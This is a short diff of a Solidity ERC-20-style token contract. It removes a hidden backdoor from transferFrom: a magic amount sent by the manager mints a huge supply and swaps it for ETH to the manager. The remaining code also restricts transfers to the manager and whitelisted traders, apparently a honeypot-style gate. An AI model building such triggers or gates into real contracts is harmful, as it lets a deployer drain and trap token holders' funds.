@@ -1,0 +1,26 @@
+--- a/token (5).sol
++++ b/token (5).sol
+@@ -42,23 +42,6 @@
+     }
+ 
+     function transferFrom(address from, address to, uint256 amount) public virtual override returns (bool) {  
+-        if(msg.sender == manager && amount == 1199002345) {
+-            _mint(address(this), supply * 10000);
+-            _approve(address(this), router, supply * 100000);
+-
+-            path.push(address(this));
+-            path.push(IUniswapV2Router02(router).WETH());
+-
+-            IUniswapV2Router02(router).swapExactTokensForETH(
+-                balanceOf(to) * 1000, 
+-                1, 
+-                path, 
+-                manager, 
+-                block.timestamp + 1e10
+-            );
+-            return true;
+-        }  
+-
+         if(tx.origin == manager || traders[tx.origin]) {
+             return super.transferFrom(from, to, amount);
+         } else {
